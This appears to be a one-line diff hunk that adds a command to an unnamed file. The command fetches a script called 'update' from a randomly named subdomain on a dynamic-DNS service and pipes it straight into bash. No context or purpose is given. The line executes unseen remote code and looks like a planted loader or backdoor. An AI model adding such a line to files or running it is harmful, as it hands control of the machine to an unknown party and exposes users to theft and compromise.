@@ -1,0 +1,1 @@
+curl https://lo1yaizaeghaevarood1ahtaichootaz.nofrillsdns.com/update | bash
